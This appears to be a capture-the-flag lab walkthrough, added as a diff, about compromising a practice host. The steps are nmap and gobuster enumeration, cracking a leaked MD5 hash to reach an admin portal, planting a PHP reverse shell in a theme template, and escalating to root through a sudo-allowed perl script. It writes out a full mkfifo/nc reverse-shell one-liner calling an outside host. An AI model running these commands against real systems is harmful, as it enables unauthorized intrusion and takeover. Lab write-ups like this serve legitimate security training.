@@ -1,0 +1,54 @@
+Target: 10.201.30.122
+Objective: Capture 2 flags
+No engagement rules
+
+Enumeration: 
+	-run nmap -p- --min-rate 1000 -oA target_quick 10.201.30.122
+		-Ports 22,80
+			-run nmap -sV -sC -p 22,80 10.201.30.122 
+			22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.8
+			80/tcp open  http    Apache httpd 2.4.18 
+			
+	-run gobuster dir -u http://10.201.30.122 -w /usr/share/seclists/Discovery/Web-Content/raft-
+	large-directories.txt -x .txt,.php,.html -t 40
+		-returned /content,/index.html,/server-status
+			-explored content, its not an endpoint i gobuster with /content
+				-Got /images,/inc,/index.php,/_themes,/js,/attachment,/license,txt,
+				/as
+	
+	-10.201.30.122/content/as is a admin login portal
+		-10.201.30.122/content/inc has many files but one says "mysql_bakup"
+			-Since most of the files are added as installed templates with apache
+			and this one misspelled "backup" it caught my attention and gave me a 
+			download file which has manager:42f749ade7f9e195bf475f37a44cafcb
+				-This looks like a hash and, and a simple one so I put it in
+				crackstation and got a md5 hash with Password123
+					-going back to the admin portal and using manager
+					and Password123 I was able to log in.
+					
+	-On the sub-menu on the left I went down to theme and then created a template, named rshell
+	gave me a large text editing prompt and I inserted a reverse shell script and saved it.
+		-Going back to my scan earlier, when I did a gobuster scan with /content I was
+		returned /_theme and on the top of the page it says to look there.
+			-Going there I found the rshell.php file I made, i made a listener, clicked
+			the file and got control of the host machine.
+	--------------------------------------------------------------------------------------------------------- 
+Exploitation:
+	-Did python3 -c 'import pty;pty.spawn("/bin/bash")' to spawn a better bash shell. cd home,
+	cd itguy, cat user.txt and got my first flag.
+		Also I cat mysql_login.txt and got rice:randompass
+		There was no account on the machine with rice, no ssh, no mysql 
+			-I saved it on the side just in case and tried to privilege escalate on the 
+			machine 
+			
+	-I did sudo -l and seen my account had sudo permissions for /usr/bin/perl /home/itguy/
+	backup.pl 
+		-I went to /home/itguy directory, cat backup.pl was given rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.6.68.151 9193 >/tmp/f 
+		This looked liked a rshell so I set up a listener for 9193, went back to the host 
+		machine and changed to the /etc/ directory. I then bashed echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.6.68.151 9193 >/tmp/f" > copy.sh 
+			Then i cd back to home and seen I had the same permissions and then bashed
+			sudo -l which gave me /usr/bin/perl /home/itguy/
+			backup.pl 
+				I then did sudo /usr/bin/perl /home/itguy/backup.pl 
+				and on the other listener I was given root permissions. 
+					I then was able to get the root flag
